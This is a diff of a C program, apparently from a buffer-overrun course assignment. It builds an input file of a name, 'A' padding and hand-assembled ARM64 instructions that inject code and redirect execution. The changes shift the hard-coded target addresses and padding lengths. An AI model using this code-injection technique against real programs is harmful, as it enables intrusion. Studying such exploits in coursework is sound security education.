@@ -12,7 +12,7 @@ int main() {
     unsigned int movCode;
     unsigned int storeCode;
     unsigned int branchCode;
-    unsigned long targetAddr = 0x420068;
+    unsigned long targetAddr = 0x42006c;
     int buffer;
     char name[] = "Vince & Rash";
 
@@ -20,11 +20,11 @@ int main() {
 
     fwrite(&name, sizeof(char), sizeof name, psFile);
 
-    for (buffer = 13; buffer < 16; buffer++) {
+    for (buffer = 13; buffer < 10; buffer++) {
         fputc(0x41, psFile);
     }
 
-    adrCode = MiniAssembler_adr(0, 0x420044, 0x420068);
+    adrCode = MiniAssembler_adr(0, 0x420044, 0x42006c);
     fprintf(stderr, "adrCode = 0x%08x\n", adrCode);
     fwrite(&adrCode, sizeof(unsigned int), 1, psFile);
 
@@ -34,10 +34,10 @@ int main() {
     storeCode = MiniAssembler_strb(1, 0);
     fwrite(&storeCode, sizeof(unsigned int), 1, psFile);
 
-    branchCode = MiniAssembler_b(0x40089c, 0x420074);
+    branchCode = MiniAssembler_b(0x40089c, 0x420078);
     fwrite(&branchCode, sizeof(unsigned int), 1, psFile);
 
-    for (buffer = 32; buffer < 48; buffer++) {
+    for (buffer = 36; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
